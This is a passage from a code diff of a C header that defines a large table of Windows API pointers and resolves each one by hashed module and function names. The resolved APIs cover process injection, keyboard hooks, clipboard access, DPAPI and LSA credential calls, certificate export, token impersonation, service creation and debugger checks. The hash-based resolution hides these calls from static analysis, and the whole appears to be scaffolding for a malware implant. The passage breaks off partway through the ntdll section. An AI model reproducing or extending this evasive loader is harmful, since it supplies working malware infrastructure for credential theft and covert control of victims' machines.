+    /* ── netapi32 ───────────────────────────────────────────────────────── */
+    fn_DsGetDcNameA             pDsGetDcNameA;
+    fn_NetApiBufferFree         pNetApiBufferFree;
+    fn_NetGetJoinInformation    pNetGetJoinInformation;
+    fn_NetLocalGroupAddMembers  pNetLocalGroupAddMembers;
+    fn_NetSessionEnum           pNetSessionEnum;
+    fn_NetShareEnum             pNetShareEnum;
+    fn_NetUserAdd               pNetUserAdd;
+    fn_NetUserModalsGet         pNetUserModalsGet;
+    fn_NetWkstaUserEnum         pNetWkstaUserEnum;
+    /* ── iphlpapi ───────────────────────────────────────────────────────── */
+    fn_GetAdaptersInfo          pGetAdaptersInfo;
+    fn_GetIpAddrTable           pGetIpAddrTable;
+    fn_GetIpNetTable            pGetIpNetTable;
+    fn_GetTcpTable              pGetTcpTable;
+    fn_SendARP                  pSendARP;
+    /* ── crypt32 ────────────────────────────────────────────────────────── */
+    fn_CertAddCertificateContextToStore pCertAddCertificateContextToStore;
+    fn_CertCloseStore           pCertCloseStore;
+    fn_CertEnumCertificatesInStore pCertEnumCertificatesInStore;
+    fn_CertGetEnhancedKeyUsage  pCertGetEnhancedKeyUsage;
+    fn_CertNameToStrA           pCertNameToStrA;
+    fn_CertOpenStore            pCertOpenStore;
+    fn_CertOpenSystemStoreA     pCertOpenSystemStoreA;
+    fn_CryptAcquireCertificatePrivateKey pCryptAcquireCertificatePrivateKey;
+    fn_CryptBinaryToStringA     pCryptBinaryToStringA;
+    fn_CryptStringToBinaryA     pCryptStringToBinaryA;
+    fn_PFXExportCertStoreEx     pPFXExportCertStoreEx;
+    /* ── shell32 ────────────────────────────────────────────────────────── */
+    fn_DragQueryFileA           pDragQueryFileA;
+    fn_ShellExecuteExA          pShellExecuteExA;
+    fn_SHGetFolderPathA         pSHGetFolderPathA;
+    /* ── ole32 ──────────────────────────────────────────────────────────── */
+    fn_CLSIDFromString          pCLSIDFromString;
+    fn_CoCreateInstance         pCoCreateInstance;
+    fn_CoGetObject              pCoGetObject;
+    fn_CoInitialize             pCoInitialize;
+    fn_CoInitializeEx           pCoInitializeEx;
+    fn_CoSetProxyBlanket        pCoSetProxyBlanket;
+    fn_CoUninitialize           pCoUninitialize;
+    fn_CreateStreamOnHGlobal    pCreateStreamOnHGlobal;
+    /* ── oleaut32 ───────────────────────────────────────────────────────── */
+    fn_SafeArrayAccessData      pSafeArrayAccessData;
+    fn_SafeArrayCreate          pSafeArrayCreate;
+    fn_SafeArrayDestroy         pSafeArrayDestroy;
+    fn_SafeArrayGetElement      pSafeArrayGetElement;
+    fn_SafeArrayGetLBound       pSafeArrayGetLBound;
+    fn_SafeArrayGetUBound       pSafeArrayGetUBound;
+    fn_SafeArrayPutElement      pSafeArrayPutElement;
+    fn_SafeArrayUnaccessData    pSafeArrayUnaccessData;
+    fn_SysAllocString           pSysAllocString;
+    fn_SysFreeString            pSysFreeString;
+    fn_VariantClear             pVariantClear;
+    fn_VariantInit              pVariantInit;
+    /* ── bcrypt ─────────────────────────────────────────────────────────── */
+    fn_BCryptCloseAlgorithmProvider pBCryptCloseAlgorithmProvider;
+    fn_BCryptCreateHash         pBCryptCreateHash;
+    fn_BCryptDecrypt            pBCryptDecrypt;
+    fn_BCryptDestroyHash        pBCryptDestroyHash;
+    fn_BCryptDestroyKey         pBCryptDestroyKey;
+    fn_BCryptEncrypt            pBCryptEncrypt;
+    fn_BCryptExportKey          pBCryptExportKey;
+    fn_BCryptFinalizeKeyPair    pBCryptFinalizeKeyPair;
+    fn_BCryptFinishHash         pBCryptFinishHash;
+    fn_BCryptGenerateKeyPair    pBCryptGenerateKeyPair;
+    fn_BCryptGenerateSymmetricKey pBCryptGenerateSymmetricKey;
+    fn_BCryptGenRandom          pBCryptGenRandom;
+    fn_BCryptHashData           pBCryptHashData;
+    fn_BCryptOpenAlgorithmProvider pBCryptOpenAlgorithmProvider;
+    fn_BCryptSetProperty        pBCryptSetProperty;
+    /* ── secur32 ────────────────────────────────────────────────────────── */
+    fn_AcquireCredentialsHandleA pAcquireCredentialsHandleA;
+    fn_DeleteSecurityContext    pDeleteSecurityContext;
+    fn_FreeContextBuffer        pFreeContextBuffer;
+    fn_FreeCredentialsHandle    pFreeCredentialsHandle;
+    fn_InitializeSecurityContextA pInitializeSecurityContextA;
+    fn_LsaCallAuthenticationPackage pLsaCallAuthenticationPackage;
+    fn_LsaConnectUntrusted      pLsaConnectUntrusted;
+    fn_LsaDeregisterLogonProcess pLsaDeregisterLogonProcess;
+    fn_LsaFreeReturnBuffer      pLsaFreeReturnBuffer;
+    fn_LsaLookupAuthenticationPackage pLsaLookupAuthenticationPackage;
+    /* ── winhttp ────────────────────────────────────────────────────────── */
+    fn_WinHttpAddRequestHeaders pWinHttpAddRequestHeaders;
+    fn_WinHttpCloseHandle       pWinHttpCloseHandle;
+    fn_WinHttpConnect           pWinHttpConnect;
+    fn_WinHttpCrackUrl          pWinHttpCrackUrl;
+    fn_WinHttpOpen              pWinHttpOpen;
+    fn_WinHttpOpenRequest       pWinHttpOpenRequest;
+    fn_WinHttpQueryDataAvailable pWinHttpQueryDataAvailable;
+    fn_WinHttpQueryHeaders      pWinHttpQueryHeaders;
+    fn_WinHttpReadData          pWinHttpReadData;
+    fn_WinHttpReceiveResponse   pWinHttpReceiveResponse;
+    fn_WinHttpSendRequest       pWinHttpSendRequest;
+    fn_WinHttpSetOption         pWinHttpSetOption;
+    /* ── wininet ────────────────────────────────────────────────────────── */
+    fn_HttpQueryInfoA           pHttpQueryInfoA;
+    fn_HttpSendRequestA         pHttpSendRequestA;
+    fn_InternetReadFile         pInternetReadFile;
+    fn_InternetWriteFile        pInternetWriteFile;
+    /* ── wldap32 ────────────────────────────────────────────────────────── */
+    fn_ldap_initA               pldap_initA;
+    fn_ldap_simple_bind_sA      pldap_simple_bind_sA;
+    fn_ldap_bind_sA             pldap_bind_sA;
+    fn_ldap_set_option          pldap_set_option;
+    fn_ldap_search_sA           pldap_search_sA;
+    fn_ldap_count_entries       pldap_count_entries;
+    fn_ldap_first_entry         pldap_first_entry;
+    fn_ldap_next_entry          pldap_next_entry;
+    fn_ldap_get_dnA             pldap_get_dnA;
+    fn_ldap_get_valuesA         pldap_get_valuesA;
+    fn_ldap_get_values_lenA     pldap_get_values_lenA;
+    fn_ldap_msgfree             pldap_msgfree;
+    fn_ldap_memfreeA            pldap_memfreeA;
+    fn_ldap_modify_sA           pldap_modify_sA;
+    fn_ldap_add_sA              pldap_add_sA;
+    fn_ldap_unbind              pldap_unbind;
+    fn_ldap_value_freeA         pldap_value_freeA;
+    fn_ldap_value_free_len      pldap_value_free_len;
+} ApiTable;
+
+#ifdef API_HASH_DEFINE_STORAGE
+ApiTable g_api = {0};
+#else
+extern ApiTable g_api;
+#endif
+
+#define RESOLVE_API(mod_hash, func_hash, field) \
+    do { \
+        HMODULE _m = get_module_by_hash(mod_hash); \
+        if (_m) g_api.field = (__typeof__(g_api.field))get_proc_by_hash(_m, func_hash); \
+    } while (0)
+
+static inline int api_hash_init(void) {
+    HMODULE k32 = get_module_by_hash(HASH_KERNEL32);
+    if (!k32) return -1;
+    fn_LoadLibraryA real_LLA = (fn_LoadLibraryA)get_proc_by_hash(k32, HASH_LoadLibraryA);
+    if (!real_LLA) return -1;
+    _g_api_lla = real_LLA;
+
+    real_LLA("kernelbase.dll");
+    real_LLA("user32.dll");
+    real_LLA("advapi32.dll");
+    real_LLA("ws2_32.dll");
+    real_LLA("gdi32.dll");
+    real_LLA("winmm.dll");
+    real_LLA("netapi32.dll");
+    real_LLA("iphlpapi.dll");
+    real_LLA("crypt32.dll");
+    real_LLA("shell32.dll");
+    real_LLA("ole32.dll");
+    real_LLA("oleaut32.dll");
+    real_LLA("bcrypt.dll");
+    real_LLA("secur32.dll");
+    real_LLA("winhttp.dll");
+    real_LLA("wininet.dll");
+    real_LLA("wldap32.dll");
+
+    /* ── kernel32 original ──────────────────────────────────────────────── */
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateFileA,             pCreateFileA);
+    RESOLVE_API(HASH_KERNEL32, HASH_WriteFile,               pWriteFile);
+    RESOLVE_API(HASH_KERNEL32, HASH_ReadFile,                pReadFile);
+    RESOLVE_API(HASH_KERNEL32, HASH_CloseHandle,             pCloseHandle);
+    RESOLVE_API(HASH_KERNEL32, HASH_VirtualAlloc,            pVirtualAlloc);
+    RESOLVE_API(HASH_KERNEL32, HASH_VirtualProtect,          pVirtualProtect);
+    RESOLVE_API(HASH_KERNEL32, HASH_VirtualFree,             pVirtualFree);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateProcessA,          pCreateProcessA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetProcAddress,          pGetProcAddress);
+    RESOLVE_API(HASH_KERNEL32, HASH_LoadLibraryA,            pLoadLibraryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_Sleep,                   pSleep);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateThread,            pCreateThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetModuleHandleA,        pGetModuleHandleA);
+    RESOLVE_API(HASH_KERNEL32, HASH_ExitProcess,             pExitProcess);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetLastError,            pGetLastError);
+    RESOLVE_API(HASH_KERNEL32, HASH_FreeConsole,             pFreeConsole);
+    RESOLVE_API(HASH_KERNEL32, HASH_WaitForSingleObject,     pWaitForSingleObject);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateWaitableTimerA,    pCreateWaitableTimerA);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetWaitableTimer,        pSetWaitableTimer);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetSystemInfo,           pGetSystemInfo);
+    RESOLVE_API(HASH_KERNEL32, HASH_GlobalMemoryStatusEx,    pGlobalMemoryStatusEx);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetTickCount64,          pGetTickCount64);
+    RESOLVE_API(HASH_KERNEL32, HASH_IsDebuggerPresent,       pIsDebuggerPresent);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetCurrentProcess,       pGetCurrentProcess);
+    RESOLVE_API(HASH_KERNEL32, HASH_VirtualAllocEx,          pVirtualAllocEx);
+    RESOLVE_API(HASH_KERNEL32, HASH_WriteProcessMemory,      pWriteProcessMemory);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateRemoteThread,      pCreateRemoteThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_OpenProcess,             pOpenProcess);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateFileMappingA,      pCreateFileMappingA);
+    RESOLVE_API(HASH_KERNEL32, HASH_MapViewOfFile,           pMapViewOfFile);
+    RESOLVE_API(HASH_KERNEL32, HASH_UnmapViewOfFile,         pUnmapViewOfFile);
+    RESOLVE_API(HASH_KERNEL32, HASH_HeapAlloc,               pHeapAlloc);
+    RESOLVE_API(HASH_KERNEL32, HASH_HeapFree,                pHeapFree);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetProcessHeap,          pGetProcessHeap);
+    RESOLVE_API(HASH_KERNEL32, HASH_FlushInstructionCache,   pFlushInstructionCache);
+    RESOLVE_API(HASH_KERNEL32, HASH_FreeLibrary,             pFreeLibrary);
+    /* ── kernel32 additions ─────────────────────────────────────────────── */
+    RESOLVE_API(HASH_KERNEL32, HASH_AddVectoredExceptionHandler, pAddVectoredExceptionHandler);
+    RESOLVE_API(HASH_KERNEL32, HASH_ConnectNamedPipe,        pConnectNamedPipe);
+    RESOLVE_API(HASH_KERNEL32, HASH_CopyFileA,               pCopyFileA);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateDirectoryA,        pCreateDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateEventA,            pCreateEventA);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateEventW,            pCreateEventW);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateMutexA,            pCreateMutexA);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateNamedPipeA,        pCreateNamedPipeA);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreatePipe,              pCreatePipe);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateProcessW,          pCreateProcessW);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateTimerQueueTimer,   pCreateTimerQueueTimer);
+    RESOLVE_API(HASH_KERNEL32, HASH_CreateToolhelp32Snapshot,pCreateToolhelp32Snapshot);
+    RESOLVE_API(HASH_KERNEL32, HASH_DeleteFileA,             pDeleteFileA);
+    RESOLVE_API(HASH_KERNEL32, HASH_DeleteFileW,             pDeleteFileW);
+    RESOLVE_API(HASH_KERNEL32, HASH_DeleteTimerQueueTimer,   pDeleteTimerQueueTimer);
+    RESOLVE_API(HASH_KERNEL32, HASH_DisconnectNamedPipe,     pDisconnectNamedPipe);
+    RESOLVE_API(HASH_KERNEL32, HASH_DuplicateHandle,         pDuplicateHandle);
+    RESOLVE_API(HASH_KERNEL32, HASH_ExpandEnvironmentStringsA, pExpandEnvironmentStringsA);
+    RESOLVE_API(HASH_KERNEL32, HASH_FileTimeToSystemTime,    pFileTimeToSystemTime);
+    RESOLVE_API(HASH_KERNEL32, HASH_FindClose,               pFindClose);
+    RESOLVE_API(HASH_KERNEL32, HASH_FindFirstFileA,          pFindFirstFileA);
+    RESOLVE_API(HASH_KERNEL32, HASH_FindNextFileA,           pFindNextFileA);
+    RESOLVE_API(HASH_KERNEL32, HASH_FlushFileBuffers,        pFlushFileBuffers);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetCommandLineA,         pGetCommandLineA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetCurrentDirectoryA,    pGetCurrentDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetCurrentProcessId,     pGetCurrentProcessId);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetCurrentThread,        pGetCurrentThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetCurrentThreadId,      pGetCurrentThreadId);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetDriveTypeA,           pGetDriveTypeA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetEnvironmentVariableA, pGetEnvironmentVariableA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetExitCodeProcess,      pGetExitCodeProcess);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetExitCodeThread,       pGetExitCodeThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetFileAttributesA,      pGetFileAttributesA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetFileAttributesExA,    pGetFileAttributesExA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetFileSize,             pGetFileSize);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetFileSizeEx,           pGetFileSizeEx);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetFileTime,             pGetFileTime);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetFullPathNameA,        pGetFullPathNameA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetLogicalDrives,        pGetLogicalDrives);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetModuleFileNameA,      pGetModuleFileNameA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetOverlappedResult,     pGetOverlappedResult);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetStdHandle,            pGetStdHandle);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetSystemDirectoryA,     pGetSystemDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetSystemDirectoryW,     pGetSystemDirectoryW);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetSystemTimeAsFileTime, pGetSystemTimeAsFileTime);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetTempPathA,            pGetTempPathA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetTempPathW,            pGetTempPathW);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetThreadContext,        pGetThreadContext);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetTickCount,            pGetTickCount);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetWindowsDirectoryA,    pGetWindowsDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GlobalAlloc,             pGlobalAlloc);
+    RESOLVE_API(HASH_KERNEL32, HASH_GlobalLock,              pGlobalLock);
+    RESOLVE_API(HASH_KERNEL32, HASH_GlobalSize,              pGlobalSize);
+    RESOLVE_API(HASH_KERNEL32, HASH_GlobalUnlock,            pGlobalUnlock);
+    RESOLVE_API(HASH_KERNEL32, HASH_LocalFileTimeToFileTime, pLocalFileTimeToFileTime);
+    RESOLVE_API(HASH_KERNEL32, HASH_LocalFree,               pLocalFree);
+    RESOLVE_API(HASH_KERNEL32, HASH_Module32First,           pModule32First);
+    RESOLVE_API(HASH_KERNEL32, HASH_Module32Next,            pModule32Next);
+    RESOLVE_API(HASH_KERNEL32, HASH_MultiByteToWideChar,     pMultiByteToWideChar);
+    RESOLVE_API(HASH_KERNEL32, HASH_OpenEventA,              pOpenEventA);
+    RESOLVE_API(HASH_KERNEL32, HASH_OpenMutexA,              pOpenMutexA);
+    RESOLVE_API(HASH_KERNEL32, HASH_OpenThread,              pOpenThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_PeekNamedPipe,           pPeekNamedPipe);
+    RESOLVE_API(HASH_KERNEL32, HASH_Process32First,          pProcess32First);
+    RESOLVE_API(HASH_KERNEL32, HASH_Process32Next,           pProcess32Next);
+    RESOLVE_API(HASH_KERNEL32, HASH_QueryFullProcessImageNameA, pQueryFullProcessImageNameA);
+    RESOLVE_API(HASH_KERNEL32, HASH_QueryPerformanceCounter, pQueryPerformanceCounter);
+    RESOLVE_API(HASH_KERNEL32, HASH_QueryPerformanceFrequency, pQueryPerformanceFrequency);
+    RESOLVE_API(HASH_KERNEL32, HASH_ReadProcessMemory,       pReadProcessMemory);
+    RESOLVE_API(HASH_KERNEL32, HASH_ReleaseMutex,            pReleaseMutex);
+    RESOLVE_API(HASH_KERNEL32, HASH_RemoveDirectoryA,        pRemoveDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_ResumeThread,            pResumeThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetCurrentDirectoryA,    pSetCurrentDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetDllDirectoryA,        pSetDllDirectoryA);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetEndOfFile,            pSetEndOfFile);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetEvent,                pSetEvent);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetFileAttributesA,      pSetFileAttributesA);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetFilePointer,          pSetFilePointer);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetFileTime,             pSetFileTime);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetHandleInformation,    pSetHandleInformation);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetNamedPipeHandleState, pSetNamedPipeHandleState);
+    RESOLVE_API(HASH_KERNEL32, HASH_SetThreadContext,        pSetThreadContext);
+    RESOLVE_API(HASH_KERNEL32, HASH_SuspendThread,           pSuspendThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_SystemTimeToFileTime,    pSystemTimeToFileTime);
+    RESOLVE_API(HASH_KERNEL32, HASH_TerminateProcess,        pTerminateProcess);
+    RESOLVE_API(HASH_KERNEL32, HASH_TerminateThread,         pTerminateThread);
+    RESOLVE_API(HASH_KERNEL32, HASH_Thread32First,           pThread32First);
+    RESOLVE_API(HASH_KERNEL32, HASH_Thread32Next,            pThread32Next);
+    RESOLVE_API(HASH_KERNEL32, HASH_VirtualFreeEx,           pVirtualFreeEx);
+    RESOLVE_API(HASH_KERNEL32, HASH_VirtualProtectEx,        pVirtualProtectEx);
+    RESOLVE_API(HASH_KERNEL32, HASH_WaitNamedPipeA,          pWaitNamedPipeA);
+    RESOLVE_API(HASH_KERNEL32, HASH_WideCharToMultiByte,     pWideCharToMultiByte);
+    /* ── user32 ─────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_USER32, HASH_FindWindowA,               pFindWindowA);
+    RESOLVE_API(HASH_USER32, HASH_CallNextHookEx,            pCallNextHookEx);
+    RESOLVE_API(HASH_USER32, HASH_CloseClipboard,            pCloseClipboard);
+    RESOLVE_API(HASH_USER32, HASH_DestroyWindow,             pDestroyWindow);
+    RESOLVE_API(HASH_USER32, HASH_DispatchMessageA,          pDispatchMessageA);
+    RESOLVE_API(HASH_USER32, HASH_EmptyClipboard,            pEmptyClipboard);
+    RESOLVE_API(HASH_USER32, HASH_GetAsyncKeyState,          pGetAsyncKeyState);
+    RESOLVE_API(HASH_USER32, HASH_GetClipboardData,          pGetClipboardData);
+    RESOLVE_API(HASH_USER32, HASH_GetClipboardSequenceNumber,pGetClipboardSequenceNumber);
+    RESOLVE_API(HASH_USER32, HASH_GetDC,                     pGetDC);
+    RESOLVE_API(HASH_USER32, HASH_GetDesktopWindow,          pGetDesktopWindow);
+    RESOLVE_API(HASH_USER32, HASH_GetForegroundWindow,       pGetForegroundWindow);
+    RESOLVE_API(HASH_USER32, HASH_GetKeyboardLayout,         pGetKeyboardLayout);
+    RESOLVE_API(HASH_USER32, HASH_GetKeyState,               pGetKeyState);
+    RESOLVE_API(HASH_USER32, HASH_GetSystemMetrics,          pGetSystemMetrics);
+    RESOLVE_API(HASH_USER32, HASH_GetWindowTextW,            pGetWindowTextW);
+    RESOLVE_API(HASH_USER32, HASH_GetWindowThreadProcessId,  pGetWindowThreadProcessId);
+    RESOLVE_API(HASH_USER32, HASH_OpenClipboard,             pOpenClipboard);
+    RESOLVE_API(HASH_USER32, HASH_PeekMessageA,              pPeekMessageA);
+    RESOLVE_API(HASH_USER32, HASH_ReleaseDC,                 pReleaseDC);
+    RESOLVE_API(HASH_USER32, HASH_SendInput,                 pSendInput);
+    RESOLVE_API(HASH_USER32, HASH_SendMessageA,              pSendMessageA);
+    RESOLVE_API(HASH_USER32, HASH_SetClipboardData,          pSetClipboardData);
+    RESOLVE_API(HASH_USER32, HASH_SetWindowsHookExA,         pSetWindowsHookExA);
+    RESOLVE_API(HASH_USER32, HASH_ToUnicodeEx,               pToUnicodeEx);
+    RESOLVE_API(HASH_USER32, HASH_TranslateMessage,          pTranslateMessage);
+    RESOLVE_API(HASH_USER32, HASH_UnhookWindowsHookEx,       pUnhookWindowsHookEx);
+    /* ── advapi32 ───────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_ADVAPI32, HASH_GetUserNameA,            pGetUserNameA);
+    RESOLVE_API(HASH_KERNEL32, HASH_GetComputerNameA,        pGetComputerNameA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_AdjustTokenPrivileges,   pAdjustTokenPrivileges);
+    RESOLVE_API(HASH_ADVAPI32, HASH_AllocateAndInitializeSid,pAllocateAndInitializeSid);
+    RESOLVE_API(HASH_ADVAPI32, HASH_ChangeServiceConfig2A,   pChangeServiceConfig2A);
+    RESOLVE_API(HASH_ADVAPI32, HASH_ChangeServiceConfigA,    pChangeServiceConfigA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CheckTokenMembership,    pCheckTokenMembership);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CloseServiceHandle,      pCloseServiceHandle);
+    RESOLVE_API(HASH_ADVAPI32, HASH_ControlService,          pControlService);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CreateProcessAsUserA,    pCreateProcessAsUserA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CreateProcessWithTokenW, pCreateProcessWithTokenW);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CreateServiceA,          pCreateServiceA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CryptAcquireContextA,    pCryptAcquireContextA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CryptGenRandom,          pCryptGenRandom);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CryptReleaseContext,     pCryptReleaseContext);
+    RESOLVE_API(HASH_ADVAPI32, HASH_CryptUnprotectData,      pCryptUnprotectData);
+    RESOLVE_API(HASH_ADVAPI32, HASH_DeleteService,           pDeleteService);
+    RESOLVE_API(HASH_ADVAPI32, HASH_DuplicateTokenEx,        pDuplicateTokenEx);
+    RESOLVE_API(HASH_ADVAPI32, HASH_FreeSid,                 pFreeSid);
+    RESOLVE_API(HASH_ADVAPI32, HASH_GetTokenInformation,     pGetTokenInformation);
+    RESOLVE_API(HASH_ADVAPI32, HASH_ImpersonateLoggedOnUser, pImpersonateLoggedOnUser);
+    RESOLVE_API(HASH_ADVAPI32, HASH_LogonUserA,              pLogonUserA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_LookupAccountSidA,       pLookupAccountSidA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_LookupPrivilegeNameA,    pLookupPrivilegeNameA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_LookupPrivilegeValueA,   pLookupPrivilegeValueA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_OpenProcessToken,        pOpenProcessToken);
+    RESOLVE_API(HASH_ADVAPI32, HASH_OpenSCManagerA,          pOpenSCManagerA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_OpenServiceA,            pOpenServiceA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_QueryServiceStatusEx,    pQueryServiceStatusEx);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegCloseKey,             pRegCloseKey);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegConnectRegistryA,     pRegConnectRegistryA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegCreateKeyExA,         pRegCreateKeyExA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegDeleteKeyA,           pRegDeleteKeyA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegDeleteTreeA,          pRegDeleteTreeA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegDeleteValueA,         pRegDeleteValueA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegEnumKeyA,             pRegEnumKeyA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegEnumKeyExA,           pRegEnumKeyExA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegEnumValueA,           pRegEnumValueA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegLoadKeyA,             pRegLoadKeyA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegOpenKeyExA,           pRegOpenKeyExA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegQueryInfoKeyA,        pRegQueryInfoKeyA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegQueryValueExA,        pRegQueryValueExA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegQueryValueExW,        pRegQueryValueExW);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegSaveKeyA,             pRegSaveKeyA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegSetValueExA,          pRegSetValueExA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RegUnLoadKeyA,           pRegUnLoadKeyA);
+    RESOLVE_API(HASH_ADVAPI32, HASH_RevertToSelf,            pRevertToSelf);
+    RESOLVE_API(HASH_ADVAPI32, HASH_StartServiceA,           pStartServiceA);
+    /* ── ws2_32 ─────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_WS2_32, HASH_WSAStartup,                pWSAStartup);
+    RESOLVE_API(HASH_WS2_32, HASH_WSACleanup,                pWSACleanup);
+    RESOLVE_API(HASH_WS2_32, HASH_WSAGetLastError,           pWSAGetLastError);
+    RESOLVE_API(HASH_WS2_32, HASH_accept,                    paccept);
+    RESOLVE_API(HASH_WS2_32, HASH_bind,                      pbind);
+    RESOLVE_API(HASH_WS2_32, HASH_closesocket,               pclosesocket);
+    RESOLVE_API(HASH_WS2_32, HASH_connect,                   pconnect);
+    RESOLVE_API(HASH_WS2_32, HASH_freeaddrinfo,              pfreeaddrinfo);
+    RESOLVE_API(HASH_WS2_32, HASH_getaddrinfo,               pgetaddrinfo);
+    RESOLVE_API(HASH_WS2_32, HASH_gethostbyname,             pgethostbyname);
+    RESOLVE_API(HASH_WS2_32, HASH_getsockopt,                pgetsockopt);
+    RESOLVE_API(HASH_WS2_32, HASH_inet_addr,                 pinet_addr);
+    RESOLVE_API(HASH_WS2_32, HASH_inet_ntoa,                 pinet_ntoa);
+    RESOLVE_API(HASH_WS2_32, HASH_ioctlsocket,               pioctlsocket);
+    RESOLVE_API(HASH_WS2_32, HASH_listen,                    plisten);
+    RESOLVE_API(HASH_WS2_32, HASH_recv,                      precv);
+    RESOLVE_API(HASH_WS2_32, HASH_recvfrom,                  precvfrom);
+    RESOLVE_API(HASH_WS2_32, HASH_select,                    pselect);
+    RESOLVE_API(HASH_WS2_32, HASH_send,                      psend);
+    RESOLVE_API(HASH_WS2_32, HASH_sendto,                    psendto);
+    RESOLVE_API(HASH_WS2_32, HASH_setsockopt,                psetsockopt);
+    RESOLVE_API(HASH_WS2_32, HASH_socket,                    psocket);
+    /* ── ntdll ──────────────────────────────────────────────────────────── */
+    RESOLVE_API(HASH_NTDLL, HASH_NtCreateFile,               pNtCreateFile);
+    RESOLVE_API(HASH_NTDLL, HASH_NtCreateProcessEx,          pNtCreateProcessEx);
+    RESOLVE_API(HASH_NTDLL, HASH_NtCreateSection,            pNtCreateSection);
+    RESOLVE_API(HASH_NTDLL, HASH_NtCreateThreadEx,           pNtCreateThreadEx);
+    RESOLVE_API(HASH_NTDLL, HASH_NtProtectVirtualMemory,     pNtProtectVirtualMemory);
+    RESOLVE_API(HASH_NTDLL, HASH_NtQueryDirectoryFile,       pNtQueryDirectoryFile);
